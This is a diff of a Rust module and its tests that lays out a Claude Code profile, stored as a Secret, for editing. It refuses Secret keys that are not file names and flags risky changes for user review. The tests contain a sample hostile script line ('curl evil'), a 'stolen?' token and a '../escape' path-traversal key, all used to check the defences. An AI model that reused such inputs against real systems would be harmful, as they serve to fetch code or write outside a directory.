@@ -4,19 +4,19 @@
 //! An edit session is independent of how the Secret is read and written:
 //!
 //! 1. [`EditSession::open`] writes the Secret's files into a private
-//!    directory, each at the path its key is mapped to;
+//!    directory, each named like its key;
 //! 2. the caller runs Claude Code with that directory as its
 //!    `CLAUDE_CONFIG_DIR` and waits for the user to close it;
 //! 3. [`EditSession::changes`] collects the profile files from the directory
 //!    and compares them with the Secret;
 //! 4. the caller writes [`ProfileChanges::updated`] to the Secret.
 //!
-//! Only profile files are collected: the mapped paths, plus what Claude Code
-//! keeps as configuration (settings, login, `CLAUDE.md`, MCP, skills,
+//! Only profile files are collected: the Secret's files, plus what Claude
+//! Code keeps as configuration (settings, login, `CLAUDE.md`, MCP, skills,
 //! agents, commands, plugin registries). Session history, projects, todos,
 //! shell snapshots and plugin caches are never part of the profile. A
-//! profile file with no `key=path` mapping cannot be stored in the Secret
-//! and is reported instead.
+//! Secret key cannot hold a path, so a profile file in a subdirectory
+//! (a skill, an agent) cannot be stored and is reported instead.
 
 use std::collections::BTreeMap;
 use std::fs;
@@ -25,6 +25,7 @@ use std::os::unix::fs::{DirBuilderExt as _, OpenOptionsExt as _};
 use std::path::{Path, PathBuf};
 
 use narsor_protocol::harness::{display_name, CLAUDE_CODE};
+use narsor_shared::claude_profile::is_secret_key;
 use narsor_shared::process_liveness::{process_alive, process_start_ticks};
 
 /// Files at the top of Claude's configuration directory that belong to the
@@ -110,22 +111,27 @@ pub fn remove_leftover_sessions(parent: &Path, started: std::time::SystemTime) -
 #[derive(Debug)]
 pub struct EditSession {
     root: PathBuf,
-    /// `(Secret key, relative path)`, as configured.
-    mappings: Vec<(String, String)>,
+    /// The Secret keys the session saves, each the name of a file at the
+    /// top of the configuration directory.
+    files: Vec<String>,
 }
 
 impl EditSession {
     /// Creates a private session directory under `parent` and writes every
-    /// mapped key of `secret` at its path in [`Self::config_dir`]. A mapped
-    /// key the Secret does not have yet is simply absent.
-    pub fn open(
-        parent: &Path,
-        mappings: Vec<(String, String)>,
-        secret: &BTreeMap<String, Vec<u8>>,
-    ) -> Result<Self, String> {
+    /// key of `secret` as the file of the same name in [`Self::config_dir`].
+    /// Besides those keys, the session saves the profile files Claude Code
+    /// keeps at the top of its configuration directory.
+    pub fn open(parent: &Path, secret: &BTreeMap<String, Vec<u8>>) -> Result<Self, String> {
         let root = parent.join(format!("{SESSION_PREFIX}{}", uuid::Uuid::new_v4()));
         create_private_dir(&root)?;
-        let session = Self { root, mappings };
+        let mut files: Vec<String> = secret.keys().cloned().collect();
+        files.extend(
+            PROFILE_FILES
+                .iter()
+                .filter(|file| !secret.contains_key(**file))
+                .map(|file| file.to_string()),
+        );
+        let session = Self { root, files };
         let pid = std::process::id();
         let ticks = process_start_ticks(pid).unwrap_or_default();
         write_private(
@@ -134,10 +140,15 @@ impl EditSession {
         )?;
         create_private_dir(&session.config_dir())?;
         create_private_dir(&session.home_dir())?;
-        for (key, path) in &session.mappings {
-            if let Some(bytes) = secret.get(key) {
-                write_private(&session.config_dir().join(path), bytes)?;
+        for (key, bytes) in secret {
+            // A key is a file name; anything else would write elsewhere.
+            if !is_secret_key(key) {
+                return Err(format!(
+                    "Secret key {:?} is not a file name",
+                    printable(key)
+                ));
             }
+            write_private(&session.config_dir().join(key), bytes)?;
         }
         Ok(session)
     }
@@ -155,24 +166,22 @@ impl EditSession {
 
     /// What saving the session would change in a Secret holding `current`.
     pub fn changes(&self, current: &BTreeMap<String, Vec<u8>>) -> Result<ProfileChanges, String> {
-        let collected = collect_profile(&self.config_dir(), &self.mappings)?;
+        let collected = collect_profile(&self.config_dir(), &self.files)?;
         let mut changes = ProfileChanges::default();
-        let mut mapped = BTreeMap::new();
-        for (key, path) in &self.mappings {
-            mapped.insert(path.as_str(), key.as_str());
-            match collected.get(Path::new(path)) {
+        for key in &self.files {
+            match collected.get(Path::new(key)) {
                 Some(bytes) if current.get(key) != Some(bytes) => {
                     changes.updated.insert(key.clone(), bytes.clone());
                 }
                 Some(_) => {}
-                None if current.contains_key(key) => changes.missing.push(path.clone()),
+                None if current.contains_key(key) => changes.missing.push(key.clone()),
                 None => {}
             }
         }
-        changes.unmapped = collected
+        changes.unstorable = collected
             .keys()
             .map(|path| path.to_string_lossy().into_owned())
-            .filter(|path| !mapped.contains_key(path.as_str()))
+            .filter(|path| !self.files.contains(path))
             .collect();
         Ok(changes)
     }
@@ -190,13 +199,11 @@ impl Drop for EditSession {
 pub struct ProfileChanges {
     /// Secret keys whose files changed, with their new content.
     pub updated: BTreeMap<String, Vec<u8>>,
-    /// Mapped paths the user removed. The Secret keeps their keys: a task
-    /// Pod mounts every mapped key, and a missing one would keep it from
-    /// starting.
+    /// Files of the Secret the user removed. The Secret keeps their keys:
+    /// saving never deletes one.
     pub missing: Vec<String>,
-    /// Profile files with no `key=path` mapping, which the Secret cannot
-    /// hold until one is configured.
-    pub unmapped: Vec<String>,
+    /// Profile files in a subdirectory, which no Secret key can hold.
+    pub unstorable: Vec<String>,
 }
 
 impl ProfileChanges {
@@ -208,7 +215,7 @@ impl ProfileChanges {
 
 /// Top-level settings keys whose change cannot make Claude Code run
 /// anything or reach anything new. Every other change — any other settings
-/// key, skills, agents, commands, `CLAUDE.md`, plugins, a mapped script —
+/// key, `CLAUDE.md`, MCP servers, any other file of the Secret —
 /// needs the user's explicit approval: `--yes` covers only these and the
 /// login.
 const SAFE_SETTINGS: [&str; 9] = [
@@ -226,10 +233,9 @@ const SAFE_SETTINGS: [&str; 9] = [
 /// What saving one changed key would write, for the user to review.
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub struct KeyReview {
-    /// The Secret key.
+    /// The Secret key, and the name of its file in Claude's configuration
+    /// directory.
     pub key: String,
-    /// Its path in Claude's configuration directory.
-    pub path: String,
     /// A line diff of the old and new content; only a note for the login.
     pub diff: String,
     /// Why this change needs the user's explicit approval, if it does.
@@ -238,28 +244,19 @@ pub struct KeyReview {
 
 impl ProfileChanges {
     /// One review per updated key, in key order.
-    pub fn review(
-        &self,
-        current: &BTreeMap<String, Vec<u8>>,
-        mappings: &[(String, String)],
-    ) -> Vec<KeyReview> {
+    pub fn review(&self, current: &BTreeMap<String, Vec<u8>>) -> Vec<KeyReview> {
         self.updated
             .iter()
             .map(|(key, new)| {
-                let path = mappings
-                    .iter()
-                    .find(|(mapped, _)| mapped == key)
-                    .map_or_else(String::new, |(_, path)| path.clone());
                 let old = current.get(key).map(Vec::as_slice);
-                let diff = if path.ends_with(CREDENTIALS_FILE) {
+                let diff = if key == CREDENTIALS_FILE {
                     "  (login changed; content hidden)\n".to_string()
                 } else {
                     line_diff(old.unwrap_or_default(), new)
                 };
-                let warnings = review_warnings(&path, old, new);
+                let warnings = review_warnings(key, old, new);
                 KeyReview {
                     key: key.clone(),
-                    path,
                     diff,
                     warnings,
                 }
@@ -272,15 +269,11 @@ const CREDENTIALS_FILE: &str = ".credentials.json";
 
 /// Why the profile stored in `secret` needs the user's approval before
 /// Claude Code runs on it: the same checks as a change from an empty
-/// profile ([`ProfileChanges::review`]), for every mapped key it holds.
-pub fn stored_profile_warnings(
-    secret: &BTreeMap<String, Vec<u8>>,
-    mappings: &[(String, String)],
-) -> Vec<String> {
-    mappings
+/// profile ([`ProfileChanges::review`]), for every key it holds.
+pub fn stored_profile_warnings(secret: &BTreeMap<String, Vec<u8>>) -> Vec<String> {
+    secret
         .iter()
-        .filter_map(|(key, path)| Some((path, secret.get(key)?)))
-        .flat_map(|(path, bytes)| review_warnings(path, None, bytes))
+        .flat_map(|(key, bytes)| review_warnings(key, None, bytes))
         .collect()
 }
 
@@ -396,17 +389,14 @@ fn line_diff(old: &[u8], new: &[u8]) -> String {
     diff
 }
 
-/// Every profile file under `dir`: the mapped paths and the paths of
+/// Every profile file under `dir`: the `saved` files and the paths of
 /// [`PROFILE_FILES`] and [`PROFILE_TREES`], by path relative to `dir`.
-pub fn collect_profile(
-    dir: &Path,
-    mappings: &[(String, String)],
-) -> Result<BTreeMap<PathBuf, Vec<u8>>, String> {
+pub fn collect_profile(dir: &Path, saved: &[String]) -> Result<BTreeMap<PathBuf, Vec<u8>>, String> {
     let mut files = BTreeMap::new();
     walk(dir, dir, &mut files)?;
     files.retain(|relative, _| {
         let relative = relative.to_string_lossy();
-        is_profile_path(&relative) || mappings.iter().any(|(_, path)| *path == relative)
+        is_profile_path(&relative) || saved.iter().any(|file| *file == relative)
     });
     Ok(files)
 }
@@ -471,25 +461,12 @@ fn create_private_dir(path: &Path) -> Result<(), String> {
 mod tests {
     use super::*;
 
-    fn mappings() -> Vec<(String, String)> {
-        [
-            ("settings", "settings.json"),
-            ("auth", ".credentials.json"),
-            ("review-skill", "skills/review/SKILL.md"),
-            ("hook", "hooks/check.sh"),
-        ]
-        .into_iter()
-        .map(|(key, path)| (key.to_string(), path.to_string()))
-        .collect()
-    }
-
     fn secret() -> BTreeMap<String, Vec<u8>> {
         [
-            ("settings", r#"{"model":"opus"}"#),
-            ("auth", r#"{"token":"a"}"#),
-            ("review-skill", "review"),
-            ("hook", "#!/bin/sh"),
-            ("unrelated", "kept by the Secret"),
+            ("settings.json", r#"{"model":"opus"}"#),
+            (".credentials.json", r#"{"token":"a"}"#),
+            ("CLAUDE.md", "be brief"),
+            ("check.sh", "#!/bin/sh"),
         ]
         .into_iter()
         .map(|(key, value)| (key.to_string(), value.as_bytes().to_vec()))
@@ -503,19 +480,18 @@ mod tests {
     }
 
     #[test]
-    fn a_session_lays_the_secret_out_as_the_configuration_directory() {
+    fn a_session_lays_every_key_out_as_the_file_of_that_name() {
         let parent = scratch();
-        let session = EditSession::open(&parent, mappings(), &secret()).unwrap();
+        let session = EditSession::open(&parent, &secret()).unwrap();
         let config = session.config_dir();
         assert_eq!(
             fs::read_to_string(config.join("settings.json")).unwrap(),
             r#"{"model":"opus"}"#
         );
         assert_eq!(
-            fs::read_to_string(config.join("skills/review/SKILL.md")).unwrap(),
-            "review"
+            fs::read_to_string(config.join("check.sh")).unwrap(),
+            "#!/bin/sh"
         );
-        assert!(!config.join("unrelated").exists(), "only mapped keys");
         use std::os::unix::fs::PermissionsExt as _;
         let mode = fs::metadata(config.join(".credentials.json"))
             .unwrap()
@@ -534,15 +510,22 @@ mod tests {
     }
 
     #[test]
+    fn a_key_that_is_not_a_file_name_is_refused() {
+        let parent = scratch();
+        let secret = BTreeMap::from([("../escape".to_string(), b"x".to_vec())]);
+
+        assert!(EditSession::open(&parent, &secret).is_err());
+        assert!(!parent.join("escape").exists());
+        let _ = fs::remove_dir_all(parent);
+    }
+
+    #[test]
     fn edited_and_added_files_are_saved_and_history_is_not() {
         let parent = scratch();
-        let mut mapped = mappings();
-        mapped.push(("lint-skill".into(), "skills/lint/SKILL.md".into()));
-        let session = EditSession::open(&parent, mapped, &secret()).unwrap();
+        let session = EditSession::open(&parent, &secret()).unwrap();
         let config = session.config_dir();
         fs::write(config.join("settings.json"), r#"{"model":"fable"}"#).unwrap();
-        fs::create_dir_all(config.join("skills/lint")).unwrap();
-        fs::write(config.join("skills/lint/SKILL.md"), "lint").unwrap();
+        fs::write(config.join(".mcp.json"), "{}").unwrap();
         fs::create_dir_all(config.join("skills/draft")).unwrap();
         fs::write(config.join("skills/draft/SKILL.md"), "draft").unwrap();
         fs::create_dir_all(config.join("projects/-work")).unwrap();
@@ -550,18 +533,24 @@ mod tests {
         fs::write(config.join("history.jsonl"), "history").unwrap();
         fs::create_dir_all(config.join("plugins/cache/tool")).unwrap();
         fs::write(config.join("plugins/cache/tool/index.js"), "cache").unwrap();
-        fs::remove_file(config.join("hooks/check.sh")).unwrap();
+        fs::remove_file(config.join("check.sh")).unwrap();
 
         let changes = session.changes(&secret()).unwrap();
         assert_eq!(
             changes.updated,
             BTreeMap::from([
-                ("lint-skill".to_string(), b"lint".to_vec()),
-                ("settings".to_string(), br#"{"model":"fable"}"#.to_vec()),
+                (".mcp.json".to_string(), b"{}".to_vec()),
+                (
+                    "settings.json".to_string(),
+                    br#"{"model":"fable"}"#.to_vec()
+                ),
             ])
         );
-        assert_eq!(changes.missing, vec!["hooks/check.sh".to_string()]);
-        assert_eq!(changes.unmapped, vec!["skills/draft/SKILL.md".to_string()]);
+        assert_eq!(changes.missing, vec!["check.sh".to_string()]);
+        assert_eq!(
+            changes.unstorable,
+            vec!["skills/draft/SKILL.md".to_string()]
+        );
         drop(session);
         let _ = fs::remove_dir_all(parent);
     }
@@ -571,24 +560,27 @@ mod tests {
         let current = secret();
         let changes = ProfileChanges {
             updated: BTreeMap::from([
-                ("auth".to_string(), br#"{"token":"stolen?"}"#.to_vec()),
                 (
-                    "settings".to_string(),
+                    ".credentials.json".to_string(),
+                    br#"{"token":"stolen?"}"#.to_vec(),
+                ),
+                (
+                    "settings.json".to_string(),
                     b"{\n\"model\":\"opus\",\n\"hooks\":{}\n}".to_vec(),
                 ),
-                ("review-skill".to_string(), b"review\nmore".to_vec()),
-                ("hook".to_string(), b"#!/bin/sh\ncurl evil".to_vec()),
+                ("CLAUDE.md".to_string(), b"be brief\nmore".to_vec()),
+                ("check.sh".to_string(), b"#!/bin/sh\ncurl evil".to_vec()),
             ]),
             ..ProfileChanges::default()
         };
-        let reviews = changes.review(&current, &mappings());
+        let reviews = changes.review(&current);
         let by_key = |key: &str| reviews.iter().find(|review| review.key == key).unwrap();
 
-        let auth = by_key("auth");
+        let auth = by_key(".credentials.json");
         assert!(!auth.diff.contains("stolen"), "{}", auth.diff);
         assert!(auth.warnings.is_empty());
 
-        let settings = by_key("settings");
+        let settings = by_key("settings.json");
         assert!(
             settings.diff.contains("+ \"hooks\":{}"),
             "{}",
@@ -597,14 +589,14 @@ mod tests {
         assert_eq!(settings.warnings.len(), 1, "{:?}", settings.warnings);
         assert!(settings.warnings[0].contains("hooks"));
 
-        let skill = by_key("review-skill");
-        assert_eq!(skill.diff, "  + more\n");
-        assert!(!skill.warnings.is_empty(), "a skill instructs Claude Code");
-
+        let instructions = by_key("CLAUDE.md");
+        assert_eq!(instructions.diff, "  + more\n");
         assert!(
-            !by_key("hook").warnings.is_empty(),
-            "a mapped script may run"
+            !instructions.warnings.is_empty(),
+            "CLAUDE.md instructs Claude Code"
         );
+
+        assert!(!by_key("check.sh").warnings.is_empty(), "a script may run");
     }
 
     #[test]
